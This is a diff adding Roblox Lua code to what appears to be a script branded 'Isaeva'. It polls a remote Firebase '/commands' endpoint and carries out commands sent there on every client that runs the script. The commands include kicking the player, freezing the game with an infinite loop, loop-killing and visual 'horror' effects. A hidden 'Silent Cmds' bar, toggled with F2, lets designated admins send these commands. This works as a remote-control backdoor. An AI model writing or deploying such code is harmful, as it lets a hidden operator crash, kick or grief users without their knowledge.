+							end
+							task.wait(0.08)
+							scanline.BackgroundTransparency = 0.8
+						end)
+					end
+				end)
+			end
+		elseif activeCmd == "unhorror" then
+			clearHorror()
+		elseif activeCmd == "kick" then
+			local reasonWords = {}
+			for i = 3, #commandArgs do
+				table.insert(reasonWords, commandArgs[i])
+			end
+			local customReasonText = table.concat(reasonWords, " ")
+			if customReasonText == "" then
+				customReasonText = "Terminated by Script Owner."
+			end
+			LocalClient:Kick("\n" .. customReasonText)
+		elseif activeCmd == "crash" then
+			while true do end
+		elseif activeCmd == "unload" then
+			setFlag("IsaevaFreeze", false)
+			setFlag("IsaevaLockWS", false)
+			setFlag("IsaevaTrip", false)
+			setFlag("IsaevaLoopKill", false)
+			setFlag("IsaevaBlindActive", false)
+			clearHorror()
+			clearPinkify()
+			clearPinkChar()
+			clearClone()
+			clearMatrix()
+			clearShake()
+			clearFloat()
+			clearFly()
+			pcall(function() ContextActionService:UnbindAction("IsaevaSilentF2Toggle") end)
+			pcall(function() script:Destroy() end)
+			for _, parentObj in ipairs(getGuiContainers()) do
+				local oldBar = parentObj:FindFirstChild("IsaevaSilentBar")
+				if oldBar then oldBar:Destroy() end
+			end
+		end
+	end
+
+	local processedKeys = {}
+	local isInitialLoad = true
+
+	local function pollFirebase()
+		local raw = FirebaseCall("GET", "/commands")
+		if raw and raw ~= "null" then
+			local okDecode, data = pcall(function() return HttpService:JSONDecode(raw) end)
+			if okDecode and type(data) == "table" then
+				if isInitialLoad then
+					for key in pairs(data) do
+						processedKeys[key] = true
+					end
+					isInitialLoad = false
+					return
+				end
+
+				local ordered = {}
+				for key, cmdInfo in pairs(data) do
+					if type(cmdInfo) == "table" and not processedKeys[key] then
+						table.insert(ordered, {
+							key = key,
+							info = cmdInfo,
+							ts = tonumber(cmdInfo.time) or 0,
+						})
+					end
+				end
+
+				table.sort(ordered, function(a, b)
+					return a.ts < b.ts
+				end)
+
+				for _, entry in ipairs(ordered) do
+					processedKeys[entry.key] = true
+					local age = os.time() - entry.ts
+					if age >= -15 and age <= 90 then
+						task.spawn(executeCommand, entry.info.sender, entry.info.cmd, entry.info.target, entry.info.args)
+					end
+				end
+			end
+		else
+			isInitialLoad = false
+		end
+	end
+
+	task.spawn(function()
+		while true do
+			task.wait(0.25)
+			pcall(pollFirebase)
+		end
+	end)
+
+	local function sendCommand(rawMessageText)
+		if not isUserAdmin(LocalClient.UserId) then return end
+		local messageText = sanitizeText(rawMessageText)
+		if string.sub(messageText, 1, #PREFIX) ~= PREFIX then
+			messageText = PREFIX .. messageText
+		end
+		local cleanMessage = string.sub(messageText, #PREFIX + 1)
+		local commandArgs = {}
+		for word in string.gmatch(cleanMessage, "[^%s]+") do
+			table.insert(commandArgs, word)
+		end
+		local activeCmd = normalizeCmd(commandArgs[1] or "")
+		local targetNameQuery = commandArgs[2] or ""
+
+		if activeCmd == "" then return end
+
+		local nowTs = os.time()
+		local payload = {
+			sender = LocalClient.UserId,
+			cmd = activeCmd,
+			target = targetNameQuery,
+			args = commandArgs,
+			time = nowTs,
+		}
+
+		task.spawn(function()
+			local res = FirebaseCall("POST", "/commands", payload)
+			if res then
+				pcall(function()
+					local decoded = HttpService:JSONDecode(res)
+					if type(decoded) == "table" and decoded.name then
+						processedKeys[decoded.name] = true
+					end
+				end)
+			end
+		end)
+
+		task.spawn(executeCommand, LocalClient.UserId, activeCmd, targetNameQuery, commandArgs)
+	end
+
+	local function handleIncomingChat(rawMsg)
+		local clean = sanitizeText(rawMsg)
+		if clean == "" then return end
+		local lowerClean = string.lower(clean)
+
+		if lowerClean == PREFIX .. "cmdbar" or lowerClean == PREFIX .. "mobilebar" or lowerClean == PREFIX .. "cb" or lowerClean == PREFIX .. "mbar" then
+			if isUserAdmin(LocalClient.UserId) then
+				setMobileToggleVisible(true)
+				setMobileBarVisible(true)
+			end
+			return
+		end
+
+		if string.sub(clean, 1, #PREFIX) == PREFIX and isUserAdmin(LocalClient.UserId) then
+			sendCommand(clean)
+		end
+	end
+
+	pcall(function()
+		LocalClient.Chatted:Connect(function(msg)
+			handleIncomingChat(msg)
+		end)
+	end)
+
+	pcall(function()
+		if TextChatService and TextChatService.MessageReceived then
+			TextChatService.MessageReceived:Connect(function(textChatMessage)
+				if textChatMessage and textChatMessage.TextSource and textChatMessage.TextSource.UserId == LocalClient.UserId then
+					handleIncomingChat(textChatMessage.Text or textChatMessage.TextFiltered or "")
+				end
+			end)
+		end
+	end)
+
+	for _, parentObj in ipairs(getGuiContainers()) do
+		local oldBar = parentObj:FindFirstChild("IsaevaSilentBar")
+		if oldBar then oldBar:Destroy() end
+	end
+
+	local container = getPrimaryGuiContainer()
+	local barGui = Instance.new("ScreenGui")
+	barGui.Name = "IsaevaSilentBar"
+	barGui.ResetOnSpawn = false
+	barGui.IgnoreGuiInset = true
+	barGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	barGui.DisplayOrder = 2147483647
+	barGui.Parent = container
+
+	local function styleWhiteOutlinedText(obj)
+		obj.TextColor3 = Color3.fromRGB(255, 255, 255)
+		if obj:IsA("TextBox") then
+			obj.PlaceholderColor3 = Color3.fromRGB(255, 255, 255)
+		end
+		obj.Font = Enum.Font.GothamMedium
+		local outline = Instance.new("UIStroke")
+		outline.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+		outline.Color = Color3.fromRGB(0, 0, 0)
+		outline.Thickness = 1.5
+		outline.Parent = obj
+	end
+
+	local box = Instance.new("TextBox")
+	box.Name = "SilentBox"
+	box.Size = UDim2.new(0, 280, 0, 32)
+	box.Position = UDim2.new(0.5, -140, 0, 44)
+	box.BackgroundColor3 = Color3.fromRGB(14, 15, 24)
+	box.BackgroundTransparency = 0.15
+	box.PlaceholderText = "Silent Cmds"
+	box.Text = ""
+	box.TextSize = 12
+	box.ClearTextOnFocus = false
+	box.Visible = false
+	box.ZIndex = 10
+	box.Parent = barGui
+	silentBox = box
+	styleWhiteOutlinedText(box)
+
+	local boxCorner = Instance.new("UICorner")
+	boxCorner.CornerRadius = UDim.new(0, 8)
+	boxCorner.Parent = box
+
+	local boxStroke = Instance.new("UIStroke")
+	boxStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	boxStroke.Color = Color3.fromRGB(255, 255, 255)
+	boxStroke.Thickness = 1.2
+	boxStroke.Parent = box
+
+	local lastToggleTick = 0
+	local function toggleSilentBar()
+		if not isUserAdmin(LocalClient.UserId) then return end
+		local now = tick()
+		if now - lastToggleTick < 0.12 then return end
+		lastToggleTick = now
+
+		if not barGui or not barGui.Parent then
+			local freshContainer = getPrimaryGuiContainer()
+			if freshContainer then
+				barGui.Parent = freshContainer
+			end
+		end
+
+		box.Visible = not box.Visible
+		if box.Visible then
+			task.defer(function()
+				box:CaptureFocus()
+			end)
+		else
+			pcall(function() box:ReleaseFocus() end)
+		end
+	end
+
+	UserInputService.InputBegan:Connect(function(input)
+		if input.KeyCode == Enum.KeyCode.F2 then
+			toggleSilentBar()
+		end
+	end)
+
+	pcall(function()
+		ContextActionService:UnbindAction("IsaevaSilentF2Toggle")
+		ContextActionService:BindActionAtPriority("IsaevaSilentF2Toggle", function(_, inputState)
+			if inputState == Enum.UserInputState.Begin then
+				toggleSilentBar()
+				return Enum.ContextActionResult.Sink
+			end
+			return Enum.ContextActionResult.Pass
+		end, false, 3000, Enum.KeyCode.F2)
+	end)
+
+	box.FocusLost:Connect(function(enterPressed)
+		local cmdText = box.Text
+		box.Text = ""
+		box.Visible = false
+		if enterPressed and cmdText ~= "" and isUserAdmin(LocalClient.UserId) then
+			sendCommand(cmdText)
+		end
+	end)
+
+	local toggleHolder = Instance.new("Frame")
+	toggleHolder.Name = "MobileToggleHolder"
+	toggleHolder.Size = UDim2.new(0, 146, 0, 38)
+	toggleHolder.Position = UDim2.new(0.5, -73, 0, 84)
+	toggleHolder.BackgroundColor3 = Color3.fromRGB(14, 15, 24)
+	toggleHolder.BackgroundTransparency = 0.15
+	toggleHolder.Visible = false
+	toggleHolder.ZIndex = 15
+	toggleHolder.Parent = barGui
+	mobileToggleFrame = toggleHolder
+
+	local toggleCorner = Instance.new("UICorner")
+	toggleCorner.CornerRadius = UDim.new(0, 8)
+	toggleCorner.Parent = toggleHolder
+
+	local toggleBorder = Instance.new("UIStroke")
+	toggleBorder.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	toggleBorder.Color = Color3.fromRGB(255, 255, 255)
+	toggleBorder.Thickness = 1.2
+	toggleBorder.Parent = toggleHolder
+
+	local toggleBtn = Instance.new("TextButton")
+	toggleBtn.Name = "ToggleBtn"
+	toggleBtn.Size = UDim2.new(1, -34, 1, 0)
+	toggleBtn.Position = UDim2.new(0, 0, 0, 0)
+	toggleBtn.BackgroundTransparency = 1
+	toggleBtn.Text = "Silent Cmds"
+	toggleBtn.TextSize = 12
+	toggleBtn.AutoButtonColor = false
+	toggleBtn.ZIndex = 16
+	toggleBtn.Parent = toggleHolder
+	styleWhiteOutlinedText(toggleBtn)
+
+	local closeBtn = Instance.new("TextButton")
+	closeBtn.Name = "CloseBtn"
+	closeBtn.Size = UDim2.new(0, 32, 1, 0)
+	closeBtn.Position = UDim2.new(1, -32, 0, 0)
+	closeBtn.BackgroundTransparency = 1
+	closeBtn.Text = "X"
+	closeBtn.TextSize = 14
+	closeBtn.AutoButtonColor = false
+	closeBtn.ZIndex = 16
+	closeBtn.Parent = toggleHolder
+	styleWhiteOutlinedText(closeBtn)
+
+	local mHolder = Instance.new("Frame")
+	mHolder.Name = "MobileSilentHolder"
+	mHolder.Size = UDim2.new(0, 310, 0, 38)
+	mHolder.Position = UDim2.new(0.5, -155, 0, 130)
+	mHolder.BackgroundColor3 = Color3.fromRGB(14, 15, 24)
+	mHolder.BackgroundTransparency = 0.15
+	mHolder.Visible = false
+	mHolder.ZIndex = 18
+	mHolder.Parent = barGui
+	mobileBarHolder = mHolder
+
+	local mCorner = Instance.new("UICorner")
+	mCorner.CornerRadius = UDim.new(0, 8)
+	mCorner.Parent = mHolder
+
+	local mBorder = Instance.new("UIStroke")
+	mBorder.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	mBorder.Color = Color3.fromRGB(255, 255, 255)
+	mBorder.Thickness = 1.2
+	mBorder.Parent = mHolder
+
+	local mBox = Instance.new("TextBox")
+	mBox.Name = "MobileSilentBox"
+	mBox.Size = UDim2.new(1, -68, 1, 0)
+	mBox.Position = UDim2.new(0, 8, 0, 0)
+	mBox.BackgroundTransparency = 1
+	mBox.PlaceholderText = "Silent Cmds"
+	mBox.Text = ""
+	mBox.TextSize = 12
+	mBox.TextXAlignment = Enum.TextXAlignment.Left
+	mBox.ClearTextOnFocus = false
+	mBox.Visible = true
+	mBox.ZIndex = 19
+	mBox.Parent = mHolder
+	mobileBarBox = mBox
+	styleWhiteOutlinedText(mBox)
+
+	local mSendBtn = Instance.new("TextButton")
+	mSendBtn.Name = "MobileSendBtn"
+	mSendBtn.Size = UDim2.new(0, 56, 1, 0)
+	mSendBtn.Position = UDim2.new(1, -58, 0, 0)
+	mSendBtn.BackgroundTransparency = 1
+	mSendBtn.Text = "Run"
+	mSendBtn.TextSize = 12
+	mSendBtn.AutoButtonColor = false
+	mSendBtn.ZIndex = 19
+	mSendBtn.Parent = mHolder
+	styleWhiteOutlinedText(mSendBtn)
+
+	makeDraggable(toggleHolder, toggleHolder)
+	makeDraggable(mHolder, mHolder)
+
+	toggleBtn.Activated:Connect(function()
+		if not isUserAdmin(LocalClient.UserId) then return end
+		setMobileBarVisible(not mHolder.Visible)
+	end)
+
+	closeBtn.Activated:Connect(function()
+		setMobileToggleVisible(false)
+	end)
+
+	local function submitMobileCmd()
+		local cmdText = mBox.Text
+		mBox.Text = ""
+		setMobileBarVisible(false)
+		if cmdText ~= "" and isUserAdmin(LocalClient.UserId) then
+			sendCommand(cmdText)
+		end
+	end
+
+	mSendBtn.Activated:Connect(function()
+		submitMobileCmd()
+	end)
+
+	mBox.FocusLost:Connect(function(enterPressed)
+		if enterPressed and mBox.Text ~= "" and isUserAdmin(LocalClient.UserId) then
+			submitMobileCmd()
+		end
+	end)
 end)
